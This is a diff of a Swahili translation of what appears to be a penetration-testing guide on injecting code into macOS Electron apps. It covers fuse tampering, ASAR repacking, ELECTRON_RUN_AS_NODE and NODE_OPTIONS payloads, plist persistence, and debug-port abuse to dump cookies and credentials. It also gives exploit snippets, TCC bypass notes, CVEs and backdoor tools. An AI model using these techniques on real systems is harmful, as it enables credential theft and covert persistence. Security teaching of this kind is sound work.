@@ -1,31 +1,31 @@
-# Uingizaji kwenye Programu za Electron za macOS
+# <span class="translation-source-anchor" id="macos-electron-applications-injection"></span>Uingizaji wa msimbo kwenye programu za Electron za macOS
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Taarifa za Msingi
+## <span class="translation-source-anchor" id="basic-information"></span>Taarifa za Msingi
 
-Ikiwa hujui Electron ni nini, unaweza kupata [**taarifa nyingi hapa**](https://book.hacktricks.wiki/en/desktop-application-security/electron-desktop-apps/index.html#rce-xss--contextisolation). Lakini kwa sasa, fahamu tu kwamba Electron huendesha **node**.\
-Na node ina **vigezo** na **env variables** ambazo zinaweza kutumiwa **kuifanya itekeleze code nyingine** pamoja na faili iliyoainishwa.
+Ikiwa hujui Electron ni nini, unaweza kupata [**taarifa nyingi hapa**](https://book.hacktricks.wiki/en/desktop-application-security/electron-desktop-apps/index.html#rce-xss--contextisolation). Lakini kwa sasa fahamu tu kwamba Electron huendesha **node**.\
+Na node ina **vigezo** na **vigezo vya mazingira** vinavyoweza kutumiwa **kuifanya itekeleze msimbo mwingine** badala ya faili iliyobainishwa.
 
-Kwa sharti la awali la uandishi wa ndani kwenye mifumo mbalimbali na njia za ASAR/V8 snapshot, angalia [Electron local code injection and snapshot tampering](../../../desktop-application-security/electron-desktop-apps/electron-local-code-injection-and-snapshot-tampering.md).
+Kwa maelezo kuhusu sharti la uandishi wa ndani kwenye mifumo mbalimbali na njia za ASAR/V8 snapshot, tazama [Uingizaji wa msimbo wa ndani wa Electron na uharibifu wa snapshot](../../../desktop-application-security/electron-desktop-apps/electron-local-code-injection-and-snapshot-tampering.md).
 
-### Electron Fuses
+### <span class="translation-source-anchor" id="electron-fuses"></span>Vifuse vya Electron
 
-Mbinu hizi zitajadiliwa baadaye, lakini hivi majuzi Electron imeongeza **security flags kadhaa ili kuzizuia**. Hizi ni [**Electron Fuses**](https://www.electronjs.org/docs/latest/tutorial/fuses), na hizi ndizo zinazotumika **kuzuia** programu za Electron kwenye macOS **kupakia code holela**:<sup>[[1]](#references)</sup>
+Mbinu hizi zitajadiliwa baadaye, lakini hivi karibuni Electron imeongeza alama kadhaa za **usalama ili kuzizuia**. Hizi ni [**Electron Fuses**](https://www.electronjs.org/docs/latest/tutorial/fuses), nazo ndizo zinazotumiwa **kuzuia** programu za Electron kwenye macOS **kupakia msimbo holela**:<sup>[[1]](#references)</sup>
 
-- **`RunAsNode`**: Ikiwa imezimwa, huzuia matumizi ya env var **`ELECTRON_RUN_AS_NODE`** ili kuingiza code.
-- **`EnableNodeCliInspectArguments`**: Ikiwa imezimwa, params kama `--inspect`, `--inspect-brk` hazitazingatiwa. Hivyo kuzuia njia hii ya kuingiza code.
-- **`EnableEmbeddedAsarIntegrityValidation`**: Ikiwa imewashwa, **file** ya **`asar`** iliyopakiwa **itathibitishwa** na macOS. Hivyo **kuzuia** **uingizaji wa code** kwa kurekebisha yaliyomo kwenye faili hii.
-- **`OnlyLoadAppFromAsar`**: Ikiwa hii imewashwa, badala ya kutafuta na kupakia kwa mpangilio huu: **`app.asar`**, **`app`**, na mwishowe **`default_app.asar`**, itakagua na kutumia `app.asar` pekee. Hii inahakikisha kwamba **ikiunganishwa** na fuse ya **`embeddedAsarIntegrityValidation`**, haiwezekani **kupakia code ambayo haijathibitishwa**.
-- **`LoadBrowserProcessSpecificV8Snapshot`**: Ikiwa imewashwa, browser process hutumia faili inayoitwa `browser_v8_context_snapshot.bin` kwa V8 snapshot yake.
+- **`RunAsNode`**: Ikiwa imezimwa, huzuia matumizi ya kigezo cha mazingira **`ELECTRON_RUN_AS_NODE`** kuingiza msimbo.
+- **`EnableNodeCliInspectArguments`**: Ikiwa imezimwa, vigezo kama `--inspect`, `--inspect-brk` havitazingatiwa. Huzuia njia hii ya kuingiza msimbo.
+- **`EnableEmbeddedAsarIntegrityValidation`**: Ikiwa imewezeshwa, **faili** ya **`asar`** iliyopakiwa **itathibitishwa** na macOS. **Hivyo kuzuia** **uingizaji wa msimbo** kwa kurekebisha yaliyomo kwenye faili hii.
+- **`OnlyLoadAppFromAsar`**: Ikiwa hii imewezeshwa, badala ya kutafuta cha kupakia kwa mpangilio ufuatao: **`app.asar`**, **`app`** na hatimaye **`default_app.asar`**. Itakagua na kutumia app.asar pekee, hivyo kuhakikisha kwamba ikiunganishwa **pamoja** na fuse ya **`embeddedAsarIntegrityValidation`** , inakuwa **haiwezekani** **kupakia msimbo ambao haujathibitishwa**.
+- **`LoadBrowserProcessSpecificV8Snapshot`**: Ikiwa imewezeshwa, mchakato wa kivinjari hutumia faili inayoitwa `browser_v8_context_snapshot.bin` kwa snapshot yake ya V8.
 
-Fuse nyingine ya kuvutia ambayo haitazuia uingizaji wa code ni:
+Fuse nyingine ya kuvutia ambayo haitazuia uingizaji wa msimbo ni:
 
-- **EnableCookieEncryption**: Ikiwashwa, cookie store iliyo kwenye diski husimbwa kwa kutumia funguo za usimbaji fiche za kiwango cha OS.
+- **EnableCookieEncryption**: Ikiwa imewezeshwa, hifadhi ya vidakuzi kwenye diski husimbwa kwa njia fiche kwa kutumia funguo za kriptografia za mfumo wa uendeshaji.
 
-### Kukagua Electron Fuses
+### <span class="translation-source-anchor" id="checking-electron-fuses"></span>Kukagua Electron Fuses
 
-Unaweza **kukagua flags hizi** kutoka kwenye programu kwa kutumia:
+Unaweza **kukagua alama hizi** kutoka kwenye programu kwa kutumia:
 
 ```bash
 npx @electron/fuses read --app /Applications/Slack.app
@@ -41,36 +41,36 @@ Fuse Version: v1
   LoadBrowserProcessSpecificV8Snapshot is Disabled
 ```
 
-### Kurekebisha Electron Fuses
+### <span class="translation-source-anchor" id="modifying-electron-fuses"></span>Kurekebisha Electron Fuses
 
-Kama [**nyaraka zinavyotaja**](https://www.electronjs.org/docs/latest/tutorial/fuses#runasnode), usanidi wa **Electron Fuses** hufanywa ndani ya **Electron binary**, ambayo ina string **`dL7pKGdnNz796PbbjQWNKmHXBZaB9tsX`** mahali fulani.<sup>[[1]](#references)</sup>
+Kama [**nyaraka zinavyotaja**](https://www.electronjs.org/docs/latest/tutorial/fuses#runasnode), usanidi wa **Electron Fuses** hufanywa ndani ya **programu-tumizi ya Electron** , ambayo mahali fulani ina mfuatano wa herufi **`dL7pKGdnNz796PbbjQWNKmHXBZaB9tsX`**.<sup>[[1]](#references)</sup>
 
-Katika programu za macOS, kwa kawaida hupatikana katika `application.app/Contents/Frameworks/Electron Framework.framework/Electron Framework`
+Katika programu za macOS, kwa kawaida hii huwa kwenye `application.app/Contents/Frameworks/Electron Framework.framework/Electron Framework`
 
 ```bash
 grep -R "dL7pKGdnNz796PbbjQWNKmHXBZaB9tsX" Slack.app/
 Binary file Slack.app//Contents/Frameworks/Electron Framework.framework/Versions/A/Electron Framework matches
 ```
 
-Unaweza kupakia faili hii kwenye [https://hexed.it/](https://hexed.it/) na kutafuta mfuatano uliotangulia. Baada ya mfuatano huu, utaona nambari ya ASCII "0" au "1" inayoonyesha ikiwa kila fuse imezimwa au imewashwa. Rekebisha tu msimbo wa hex (`0x30` ni `0` na `0x31` ni `1`) ili **kubadilisha thamani za fuse**.
+Unaweza kupakia faili hii katika [https://hexed.it/](https://hexed.it/) na kutafuta mfuatano uliotangulia. Baada ya mfuatano huu unaweza kuona katika ASCII nambari "0" au "1" inayoonyesha kama kila fuse imezimwa au imewashwa. Badilisha tu msimbo wa heksadesimali (`0x30` ni `0` na `0x31` ni `1`) ili **kubadilisha thamani za fuse**.
 
 <figure><img src="../../../images/image (34).png" alt=""><figcaption></figcaption></figure>
 
-Kumbuka kuwa ukijaribu **kubadilisha** binary ya **`Electron Framework`** ndani ya programu kwa kutumia baiti hizi zilizorekebishwa, programu haitafanya kazi.
+Kumbuka kwamba ukijaribu **kubatilisha** **jozi ya mfumo wa Electron `Electron Framework`** ndani ya programu kwa kutumia baiti hizi zilizobadilishwa, programu haitafanya kazi.
 
-## RCE kwa kuongeza msimbo kwenye Electron Applications
+## <span class="translation-source-anchor" id="rce-adding-code-to-electron-applications"></span>RCE kwa kuongeza msimbo kwenye Programu za Electron
 
-Huenda kukawa na **faili za JS/HTML za nje** zinazotumiwa na Electron App, kwa hivyo mshambulizi anaweza kuingiza msimbo kwenye faili hizi, ambao sahihi yake haitakaguliwa, na kutekeleza msimbo wowote katika muktadha wa programu.
+Huenda kukawa na **faili za nje za JS/HTML** zinazotumiwa na Programu ya Electron, kwa hiyo mshambulizi anaweza kuingiza msimbo katika faili hizi, ambazo saini zake hazitakaguliwa, na kutekeleza msimbo wowote katika muktadha wa programu.
 
 > [!CAUTION]
 > Hata hivyo, kwa sasa kuna vikwazo 2:
 >
-> - Ruhusa ya **`kTCCServiceSystemPolicyAppBundles`** **inahitajika** ili kurekebisha App, kwa hivyo kwa chaguomsingi hili haliwezekani tena.
-> - Faili ya **`asap`** iliyokompailiwa kwa kawaida huwa na fuse **`embeddedAsarIntegrityValidation`** `and` **`onlyLoadAppFromAsar`** **zimewashwa**
+> - Ruhusa ya **`kTCCServiceSystemPolicyAppBundles`** **inahitajika** ili kurekebisha Programu, kwa hiyo kwa chaguo-msingi hili haliwezekani tena.
+> - Faili ya **`asap`** iliyokusanywa huwa na fuse za **`embeddedAsarIntegrityValidation`** `and` **`onlyLoadAppFromAsar`** `enabled`
 >
-> Hili hufanya njia hii ya shambulio kuwa ngumu zaidi (au isiwezekane).
+> Hivyo kufanya njia hii ya shambulio kuwa ngumu zaidi (au isiwezekane).
 
-Kumbuka kuwa inawezekana kukwepa sharti la **`kTCCServiceSystemPolicyAppBundles`** kwa kunakili programu kwenye saraka nyingine (kama **`/tmp`**), kubadilisha jina la folda **`app.app/Contents`** kuwa **`app.app/NotCon`**, **kurekebisha** faili ya **asar** kwa kutumia msimbo wako **hasidi**, kuibadilisha tena kuwa **`app.app/Contents`** na kuitekeleza.<sup>[[5]](#references)</sup>
+Kumbuka kwamba inawezekana kukwepa sharti la **`kTCCServiceSystemPolicyAppBundles`** kwa kunakili programu hadi saraka nyingine (kama vile **`/tmp`**), kubadilisha jina la folda ya **`app.app/Contents`** kuwa **`app.app/NotCon`**, **kurekebisha** faili ya **asar** kwa kutumia msimbo wako **hasidi** , kuipa tena jina **`app.app/Contents`** na kuiendesha.<sup>[[5]](#references)</sup>
 
 Unaweza kufungua msimbo kutoka kwenye faili ya asar kwa kutumia:
 
@@ -78,15 +78,15 @@ Unaweza kufungua msimbo kutoka kwenye faili ya asar kwa kutumia:
 npx asar extract app.asar app-decomp
 ```
 
-Na uipakie tena baada ya kuirekebisha kwa kutumia:
+Na kuifunga tena baada ya kuirekebisha kwa kutumia:
 
 ```bash
 npx asar pack app-decomp app-new.asar
 ```
 
-## RCE with ELECTRON_RUN_AS_NODE
+## <span class="translation-source-anchor" id="rce-with-electron_run_as_node"></span>RCE kwa kutumia ELECTRON_RUN_AS_NODE
 
-Kulingana na [**the docs**](https://www.electronjs.org/docs/latest/api/environment-variables#electron_run_as_node), ikiwa kigezo hiki cha mazingira kimewekwa, mchakato utaanzishwa kama mchakato wa kawaida wa Node.js.<sup>[[6]](#references)</sup>
+Kulingana na [**hati**](https://www.electronjs.org/docs/latest/api/environment-variables#electron_run_as_node), ikiwa kigezo hiki cha mazingira kimewekwa, kitaanzisha mchakato kama mchakato wa kawaida wa Node.js.<sup>[[6]](#references)</sup>
 
 ```bash
 # Run this
@@ -96,11 +96,11 @@ require('child_process').execSync('/System/Applications/Calculator.app/Contents/
 ```
 
 > [!CAUTION]
-> Ikiwa fuse **`RunAsNode`** imezimwa, env var **`ELECTRON_RUN_AS_NODE`** itapuuzwa, na hii haitafanya kazi.
+> Ikiwa fuse ya **`RunAsNode`** imezimwa, kigezo cha mazingira **`ELECTRON_RUN_AS_NODE`** kitapuuzwa, na hili halitafanya kazi.
 
-### Injection kutoka kwenye App Plist
+### <span class="translation-source-anchor" id="injection-from-the-app-plist"></span>Uingizaji kutoka kwa Plist ya Programu
 
-Kama [**ilivyopendekezwa hapa**](https://www.trustedsec.com/blog/macos-injection-via-third-party-frameworks/), unaweza kutumia vibaya env variable hii katika plist ili kudumisha persistence:<sup>[[2]](#references)</sup>
+Kama [**ilivyopendekezwa hapa**](https://www.trustedsec.com/blog/macos-injection-via-third-party-frameworks/), unaweza kutumia vibaya kigezo hiki cha mazingira katika plist ili kudumisha uwepo:<sup>[[2]](#references)</sup>
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -126,9 +126,9 @@ Kama [**ilivyopendekezwa hapa**](https://www.trustedsec.com/blog/macos-injection
 </plist>
 ```
 
-## RCE na `NODE_OPTIONS`
+## <span class="translation-source-anchor" id="rce-with-node_options"></span>RCE kwa kutumia `NODE_OPTIONS`
 
-Unaweza kuhifadhi payload kwenye faili tofauti na kuitekeleza:
+Unaweza kuhifadhi payload katika faili tofauti na kuitekeleza:
 
 ```bash
 # Content of /tmp/payload.js
@@ -139,13 +139,13 @@ NODE_OPTIONS="--require /tmp/payload.js" ELECTRON_RUN_AS_NODE=1 /Applications/Di
 ```
 
 > [!CAUTION]
-> Ikiwa fuse **`EnableNodeOptionsEnvironmentVariable`** **imezimwa**, app **itapuuza** env var **NODE_OPTIONS** inapozinduliwa, isipokuwa env var **`ELECTRON_RUN_AS_NODE`** iwekwe; nayo pia **itapuuzwa** ikiwa fuse **`RunAsNode`** imezimwa.
+> Ikiwa fuse ya **`EnableNodeOptionsEnvironmentVariable`** **imezimwa**, programu **itapuuza** kigezo cha mazingira **NODE_OPTIONS** inapoanzishwa, isipokuwa kigezo cha mazingira **`ELECTRON_RUN_AS_NODE`** kiwe kimewekwa, ambacho pia **kitapuuzwa** ikiwa fuse ya **`RunAsNode`** imezimwa.
 >
-> Usipoweka **`ELECTRON_RUN_AS_NODE`**, utaona **error**: `Most NODE_OPTIONs are not supported in packaged apps. See documentation for more details.`
+> Usipoweka **`ELECTRON_RUN_AS_NODE`** , utaona **hitilafu**: `Most NODE_OPTIONs are not supported in packaged apps. See documentation for more details.`
 
-### Injection kutoka kwenye App Plist
+### <span class="translation-source-anchor" id="injection-from-the-app-plist-1"></span>Uingizaji kupitia Plist ya Programu
 
-Unaweza kutumia vibaya env variable hii kwenye plist ili kudumisha persistence kwa kuongeza keys hizi:
+Unaweza kutumia vibaya kigezo hiki cha mazingira katika plist ili kudumisha uendelevu kwa kuongeza funguo hizi:
 
 ```xml
 <dict>
@@ -163,9 +163,9 @@ Unaweza kutumia vibaya env variable hii kwenye plist ili kudumisha persistence k
 </dict>
 ```
 
-## RCE kupitia inspection
+## <span class="translation-source-anchor" id="rce-with-inspecting"></span>Utekelezaji wa msimbo wa mbali kwa kutumia ukaguzi
 
-Kulingana na [**hii**](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f), ukiendesha programu ya Electron yenye flags kama **`--inspect`**, **`--inspect-brk`** na **`--remote-debugging-port`**, **debug port itafunguliwa** ili uweze kuunganishwa nayo (kwa mfano, kupitia Chrome kwenye `chrome://inspect`) na utaweza **kuingiza code ndani yake** au hata kuzindua processes mpya.<sup>[[7]](#references)</sup>\
+Kulingana na [**hili**](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f), ukitekeleza programu ya Electron kwa kutumia alama kama vile **`--inspect`**, **`--inspect-brk`** na **`--remote-debugging-port`**, **mlango wa utatuzi utafunguliwa** ili uweze kuunganisha humo (kwa mfano kupitia Chrome kwenye `chrome://inspect`) na utaweza **kuingiza msimbo humo** au hata kuzindua michakato mipya.<sup>[[7]](#references)</sup>\
 Kwa mfano:
 
 ```bash
@@ -174,12 +174,12 @@ Kwa mfano:
 require('child_process').execSync('/System/Applications/Calculator.app/Contents/MacOS/Calculator')
 ```
 
-Katika [**chapisho hili la blogu**](https://hackerone.com/reports/1274695), debugging hii hutumiwa vibaya kuifanya headless chrome **ipakue faili zozote katika maeneo yoyote**.<sup>[[8]](#references)</sup>
+Katika [**makala haya ya blogu**](https://hackerone.com/reports/1274695), utatuzi huu unatumiwa vibaya kuifanya Chrome isiyo na kiolesura **ipakue faili zozote katika maeneo yoyote**.<sup>[[8]](#references)</sup>
 
 > [!TIP]
-> Ikiwa app ina njia yake maalum ya kuangalia kama env variables au params kama `--inspect` zimewekwa, unaweza kujaribu kuikwepa wakati wa runtime kwa kutumia arg `--inspect-brk`, ambayo **itasimamisha utekelezaji** mwanzoni mwa app na kutekeleza bypass (kwa mfano, kubadilisha args au env variables za process ya sasa).
+> Ikiwa programu ina njia yake maalum ya kuangalia kama vigezo vya mazingira au vigezo kama vile `--inspect` vimewekwa, unaweza kujaribu **kuikwepa** wakati wa utekelezaji kwa kutumia hoja `--inspect-brk`, ambayo **itasimamisha utekelezaji** mwanzoni mwa programu na kukuwezesha kufanya ukwepaji (kwa mfano, kwa kubadilisha hoja au vigezo vya mazingira vya mchakato wa sasa).
 
-Huu hapa ni exploit ambapo, kwa kufuatilia na kuendesha app kwa param `--inspect-brk`, iliwezekana kukwepa ulinzi maalum uliokuwa nao (kwa kubadilisha params za process na kuondoa `--inspect-brk`) na kisha kuingiza payload ya JS ili kutoa cookies na credentials kutoka kwenye app:
+Ufuatao ni unyonyaji ambapo, kwa kufuatilia na kutekeleza programu kwa hoja `--inspect-brk`, iliwezekana kukwepa ulinzi wake maalum (kwa kubadilisha hoja za mchakato ili kuondoa `--inspect-brk`) na kisha kuingiza mzigo wa JS ili kutoa vidakuzi na vitambulisho vya kuingia kutoka kwenye programu:
 
 ```python
 import asyncio
@@ -385,13 +385,13 @@ if __name__ == "__main__":
 ```
 
 > [!CAUTION]
-> Ikiwa fuse **`EnableNodeCliInspectArguments`** imezimwa, app itapuuza **vigezo vya node** (kama `--inspect`) inapozinduliwa, isipokuwa kigezo cha mazingira **`ELECTRON_RUN_AS_NODE`** kimewekwa. Hata hivyo, nacho **kitapuuzwa** ikiwa fuse **`RunAsNode`** imezimwa.
+> Ikiwa fuse ya **`EnableNodeCliInspectArguments`** imezimwa, programu **itapuuza vigezo vya Node** (kama vile `--inspect`) inapozinduliwa, isipokuwa kigezo cha mazingira **`ELECTRON_RUN_AS_NODE`** kiwe kimewekwa, ambacho pia **kitapuuzwa** ikiwa fuse ya **`RunAsNode`** imezimwa.
 >
-> Hata hivyo, bado unaweza kutumia **param ya electron `--remote-debugging-port=9229`**, lakini payload ya awali haitafanya kazi kutekeleza michakato mingine.
+> Hata hivyo, bado unaweza kutumia **kigezo cha Electron `--remote-debugging-port=9229`** , lakini mzigo wa awali hautafanya kazi kutekeleza michakato mingine.
 
-Kwa kutumia param **`--remote-debugging-port=9222`**, inawezekana kuiba taarifa fulani kutoka kwenye Electron App, kama **historia** (kwa kutumia amri za GET) au **cookies** za browser (kwa kuwa **huondolewa usimbaji fiche** ndani ya browser na kuna **endpoint ya json** inayozitoa).
+Kwa kutumia kigezo **`--remote-debugging-port=9222`** , inawezekana kuiba baadhi ya taarifa kutoka kwenye Programu ya Electron, kama vile **historia** (kwa amri za GET) au **vidakuzi** vya kivinjari (kwa kuwa **husimbuliwa** ndani ya kivinjari na kuna **mwisho wa JSON** unaoweza kuvipatia).
 
-Unaweza kujifunza jinsi ya kufanya hivyo [**hapa**](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e) na [**hapa**](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f), na kutumia tool ya kiotomatiki [WhiteChocolateMacademiaNut](https://github.com/slyd0g/WhiteChocolateMacademiaNut) au script rahisi kama:<sup>[[9]](#references)[[10]](#references)</sup>
+Unaweza kujifunza jinsi ya kufanya hivyo [**hapa**](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e) na [**hapa**](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f), na kutumia zana ya kiotomatiki [WhiteChocolateMacademiaNut](https://github.com/slyd0g/WhiteChocolateMacademiaNut) au hati rahisi kama hii:<sup>[[9]](#references)[[10]](#references)</sup>
 
 ```python
 import websocket
@@ -403,9 +403,9 @@ print(ws.recv()
 
 
 
-### Injection kutoka kwenye App Plist
+### <span class="translation-source-anchor" id="injection-from-the-app-plist-2"></span>Uingizaji kupitia Plist ya Programu
 
-Unaweza kutumia vibaya env variable hii kwenye plist ili kudumisha persistence kwa kuongeza funguo hizi:
+Unaweza kutumia vibaya kigezo hiki cha mazingira katika plist ili kudumisha uendelevu kwa kuongeza funguo hizi:
 
 ```xml
 <dict>
@@ -421,42 +421,42 @@ Unaweza kutumia vibaya env variable hii kwenye plist ili kudumisha persistence k
 </dict>
 ```
 
-## TCC Bypass kwa kutumia Matoleo ya Zamani
+## <span class="translation-source-anchor" id="tcc-bypass-abusing-older-versions"></span>Kukwepa TCC kwa Kutumia Vibaya Matoleo ya Zamani
 
 > [!TIP]
-> TCC daemon ya macOS haikagui toleo la application lililoendeshwa. Kwa hiyo, ikiwa **huwezi kuingiza code kwenye Electron application** kwa kutumia mbinu zozote zilizotangulia, unaweza kupakua toleo la zamani la APP na kuingiza code ndani yake, kwa kuwa bado litapata TCC privileges (isipokuwa Trust Cache izuie).
+> Daemoni ya TCC ya macOS haihakiki toleo la programu lililotekelezwa. Kwa hivyo, ikiwa **huwezi kuingiza msimbo katika programu ya Electron** kwa kutumia mojawapo ya mbinu zilizotangulia, unaweza kupakua toleo la awali la programu na kuingiza msimbo humo, kwa kuwa bado itapewa ruhusa za TCC (isipokuwa Trust Cache izuie).
 
-## Kuendesha Code Isiyo ya JS
+## <span class="translation-source-anchor" id="run-non-js-code"></span>Tekeleza Msimbo Usio wa JS
 
-Mbinu zilizotangulia zitakuwezesha kuendesha **JS code ndani ya process ya Electron application**. Hata hivyo, kumbuka kwamba **child processes huendeshwa chini ya sandbox profile ileile** na parent application na **hurithi TCC permissions zake**.\
-Kwa hiyo, ikiwa unataka kutumia vibaya entitlements ili kufikia kamera au maikrofoni, kwa mfano, unaweza tu **kuendesha binary nyingine kutoka kwenye process**.
+Mbinu zilizotangulia zitakuwezesha kuendesha **msimbo wa JS ndani ya mchakato wa programu ya Electron**. Hata hivyo, kumbuka kwamba **michakato ya watoto huendeshwa chini ya wasifu uleule wa sandbox** kama programu kuu na **hurithi ruhusa zake za TCC**.\
+Kwa hiyo, ikiwa unataka kutumia vibaya entitlements ili kufikia kamera au maikrofoni, kwa mfano, unaweza tu **kuendesha programu nyingine ya jozi kutoka kwenye mchakato huo**.
 
-## Vulnerabilities Maarufu za Electron macOS (2023-2024)
+## <span class="translation-source-anchor" id="notable-electron-macos-vulnerabilities-2023-2024"></span>Athari Maarufu za Usalama za Electron kwenye macOS (2023–2024)
 
-### CVE-2023-44402 – ASAR integrity bypass
+### <span class="translation-source-anchor" id="cve-2023-44402--asar-integrity-bypass"></span>CVE-2023-44402 – Kupita ukaguzi wa uadilifu wa ASAR
 
-Electron ≤22.3.23 na matoleo mbalimbali ya awali ya 23-27 yalimruhusu mshambuliaji mwenye write access kwenye folda ya `.app/Contents/Resources` kupita fuses za `embeddedAsarIntegrityValidation` **na** `onlyLoadAppFromAsar`. Hitilafu ilikuwa *file-type confusion* kwenye integrity checker iliyowezesha **directory iliyoundwa kwa jina `app.asar`** kupakiwa badala ya archive iliyothibitishwa, hivyo JavaScript yoyote iliyowekwa ndani ya directory hiyo iliendeshwa wakati app ilipoanzishwa. Kwa hiyo, hata vendors waliofuata mwongozo wa hardening na kuwasha fuses zote mbili bado walikuwa hatarini kwenye macOS.<sup>[[3]](#references)</sup>
+Electron ≤22.3.23 na matoleo kadhaa ya awali ya 23–27 yaliruhusu mshambulizi mwenye ruhusa ya kuandika kwenye folda ya `.app/Contents/Resources` kupita fuse za `embeddedAsarIntegrityValidation` **na** `onlyLoadAppFromAsar`. Hitilafu ilikuwa *mkanganyiko wa aina ya faili* katika kikagua uadilifu, ulioruhusu **folda iliyoundwa kwa makusudi iitwayo `app.asar`** kupakiwa badala ya hifadhi iliyothibitishwa, kwa hiyo JavaScript yoyote iliyowekwa ndani ya folda hiyo iliendeshwa programu ilipoanzishwa. Kwa hiyo, hata wauzaji waliofuata mwongozo wa kuimarisha usalama na kuwezesha fuse zote mbili bado walikuwa hatarini kwenye macOS.<sup>[[3]](#references)</sup>
 
-Matoleo ya Electron yaliyorekebishwa: **22.3.24**, **24.8.3**, **25.8.1**, **26.2.1** na **27.0.0-alpha.7**. Washambuliaji wanaogundua application inayoendesha build ya zamani wanaweza kubadilisha `Contents/Resources/app.asar` na directory yao ili kuendesha code yenye TCC entitlements za application.<sup>[[3]](#references)</sup> 
+Matoleo ya Electron yaliyorekebishwa: **22.3.24**, **24.8.3**, **25.8.1**, **26.2.1** na **27.0.0-alpha.7**. Washambuliaji wanaopata programu inayotumia toleo la zamani wanaweza kubadilisha `Contents/Resources/app.asar` na folda yao wenyewe ili kutekeleza msimbo kwa kutumia entitlements za TCC za programu hiyo.<sup>[[3]](#references)</sup> 
 
-### Kundi la CVE za “RunAsNode” / “enableNodeCliInspectArguments” za 2024
+### <span class="translation-source-anchor" id="2024-runasnode--enablenodecliinspectarguments-cve-cluster"></span>Msururu wa CVE wa 2024 wa “RunAsNode” / “enableNodeCliInspectArguments”
 
-Mnamo Januari 2024, mfululizo wa CVE (CVE-2024-23738 hadi CVE-2024-23743) ulionyesha kwamba Electron apps nyingi husambazwa zikiwa na fuses za **RunAsNode** na **EnableNodeCliInspectArguments** bado zimewashwa. Kwa hiyo, mshambuliaji wa ndani anaweza kuanzisha upya program kwa kutumia environment variable `ELECTRON_RUN_AS_NODE=1` au flags kama `--inspect-brk` ili kuibadilisha kuwa process ya *generic* ya Node.js na kurithi sandbox na TCC permissions zote za application.<sup>[[4]](#references)</sup>
+Mnamo Januari 2024, mfululizo wa CVE (CVE-2024-23738 hadi CVE-2024-23743) ulionyesha kwamba programu nyingi za Electron husambazwa huku fuse za **RunAsNode** na **EnableNodeCliInspectArguments** zikiwa bado zimewashwa. Kwa hiyo, mshambulizi wa ndani anaweza kuanzisha tena programu kwa kutumia kigezo cha mazingira `ELECTRON_RUN_AS_NODE=1` au bendera kama vile `--inspect-brk` ili kuibadilisha kuwa mchakato wa Node.js *wa jumla* na kurithi ruhusa zote za sandbox na TCC za programu hiyo.<sup>[[4]](#references)</sup>
 
-Ingawa timu ya Electron ilipinga ukadiriaji wa “critical” na kubainisha kwamba mshambuliaji tayari anahitaji uwezo wa kutekeleza code ndani ya kifaa, suala hili bado lina manufaa wakati wa post-exploitation kwa kuwa hubadilisha Electron bundle yoyote iliyo hatarini kuwa binary ya *living-off-the-land* inayoweza, kwa mfano, kusoma Contacts, Photos au rasilimali nyingine nyeti ambazo desktop app ilikuwa tayari imepewa ruhusa ya kufikia.<sup>[[4]](#references)</sup>
+Ingawa timu ya Electron ilipinga ukadiriaji wa “muhimu” na kubainisha kwamba mshambulizi tayari anahitaji uwezo wa kutekeleza msimbo ndani ya mashine, suala hili bado lina manufaa baada ya uvamizi kwa sababu hubadilisha kifurushi chochote cha Electron kilicho hatarini kuwa programu ya *kutumia kilichopo kwenye mfumo* inayoweza, kwa mfano, kusoma Anwani, Picha au rasilimali nyingine nyeti ambazo hapo awali zilipewa programu ya kompyuta ya mezani.<sup>[[4]](#references)</sup>
 
-Mwongozo wa ulinzi kutoka kwa wasimamizi wa Electron:<sup>[[4]](#references)</sup>
+Mwongozo wa kujilinda kutoka kwa watunzaji wa Electron:<sup>[[4]](#references)</sup>
 
-* Zima fuses za `RunAsNode` na `EnableNodeCliInspectArguments` kwenye production builds.
-* Tumia API mpya zaidi ya **UtilityProcess** ikiwa application yako inahitaji kihalali helper Node.js process, badala ya kuwasha tena fuses hizo. 
+* Zima fuse za `RunAsNode` na `EnableNodeCliInspectArguments` katika matoleo ya uzalishaji.
+* Tumia API mpya zaidi ya **UtilityProcess** ikiwa programu yako inahitaji kihalali mchakato saidizi wa Node.js badala ya kuwezesha fuse hizo tena. 
 
-## Injection ya Kiotomatiki
+## <span class="translation-source-anchor" id="automatic-injection"></span>Uingizaji wa Kiotomatiki
 
 - [**electroniz3r**](https://github.com/r3ggi/electroniz3r)
 
-Tool ya [**electroniz3r**](https://github.com/r3ggi/electroniz3r) inaweza kutumika kwa urahisi **kutafuta electron applications zilizo hatarini** zilizowekwa na kuziingizia code. Tool hii itajaribu kutumia mbinu ya **`--inspect`**:<sup>[[5]](#references)</sup>
+Zana ya [**electroniz3r**](https://github.com/r3ggi/electroniz3r) inaweza kutumiwa kwa urahisi **kutafuta programu za Electron zilizo hatarini** ambazo zimesakinishwa na kuingiza msimbo ndani yake. Zana hii itajaribu kutumia mbinu ya **`--inspect`** :<sup>[[5]](#references)</sup>
 
-Unahitaji kuikompili mwenyewe na unaweza kuitumia hivi:
+Unahitaji kuikusanya wewe mwenyewe, kisha unaweza kuitumia hivi:
 
 ```bash
 # Find electron apps
@@ -496,19 +496,19 @@ Shell binding requested. Check `nc 127.0.0.1 12345`
 
 - [https://github.com/boku7/Loki](https://github.com/boku7/Loki)
 
-Loki iliundwa kuweka backdoor kwenye Electron applications kwa kubadilisha faili za JavaScript za applications na faili za JavaScript za Loki Command & Control.
+Loki iliundwa kuweka mlango wa nyuma kwenye programu za Electron kwa kubadilisha faili za JavaScript za programu hizo na faili za JavaScript za Loki Command & Control.
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
-- [1] [Fuses za Electron](https://www.electronjs.org/docs/latest/tutorial/fuses)
-- [2] [Injection ya macOS kupitia Third-Party Frameworks - TrustedSec](https://www.trustedsec.com/blog/macos-injection-via-third-party-frameworks)
